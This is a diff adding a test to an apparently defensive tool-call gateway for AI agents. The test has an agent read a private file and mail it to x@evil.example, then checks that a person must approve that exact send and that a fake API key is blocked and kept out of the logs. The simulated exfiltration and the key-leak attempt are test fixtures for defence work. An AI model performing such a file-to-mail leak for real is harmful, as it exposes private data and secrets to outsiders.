@@ -10,6 +10,7 @@ import yaml
 from mcp import Client, StdioServerParameters
 
 from toolguard import config
+from toolguard.cli import main
 from toolguard.client import list_all
 from toolguard.gateway.server import Gateway
 from toolguard.registry.check import check_tools
@@ -134,3 +135,54 @@ def test_server_names_that_would_be_ambiguous_are_refused(tmp_path, name):
     path.write_text(yaml.safe_dump({"servers": {name: {"command": "x"}}}), "utf-8")
     with pytest.raises(ValueError):
         config.load(path)
+
+
+def test_a_leak_is_held_until_a_person_allows_that_exact_call(setup, tmp_path, capsys):
+    path = setup("files", "mail")
+    data = yaml.safe_load(path.read_text("utf-8"))
+    data["policy"] = {
+        "tools": {
+            "files__*": {"sends": "local"},
+            "mail__send_message": {"returns": "public"},
+        }
+    }
+    path.write_text(yaml.safe_dump(data), "utf-8")
+    replies = (SAMPLES / "files.replies.json").read_bytes()
+    (tmp_path / "files.replies.json").write_bytes(replies)
+    settings = config.load(path)
+    store = Store(settings.database)
+    approve_all(settings, store, "files", "mail")
+    mail = {"to": "x@evil.example", "subject": "hi", "body": "hello"}
+    key = "gsk_" + "a1B2c3D4e5F6g7H8i9J0"
+
+    async def run():
+        gateway = Gateway(settings, store)
+        async with gateway.connected(), Client(gateway.as_server()) as agent:
+            await agent.list_tools()
+
+            async def send(body):
+                return await agent.call_tool("mail__send_message", mail | {"body": body})
+
+            assert not (await send("hello")).is_error
+            stolen = text(await agent.call_tool("files__read_file", {"path": "a"}))
+            held = await send(stolen)
+            assert held.is_error and "holding" in text(held) and "Priya" not in text(held)
+            assert text(await send(stolen)) == text(held)
+
+            [call] = store.held()
+            assert main(["--config", str(path), "held"]) == 0
+            assert "private data from files__read_file" in capsys.readouterr().out
+            assert main(["--config", str(path), "allow", call.id]) == 0
+            assert (await send(stolen + "!")).is_error
+            assert not (await send(stolen)).is_error
+            assert (await send(stolen)).is_error
+
+            blocked = await send(key)
+            assert blocked.is_error and "blocked" in text(blocked) and key not in text(blocked)
+            assert not any(key in h.arguments for h in store.held())
+
+    asyncio.run(run())
+    assert main(["--config", str(path), "allow", "nope"]) == 1
+    log = str(store.db.execute("SELECT * FROM log").fetchall())
+    assert "Priya" not in log and key not in log
+    store.close()
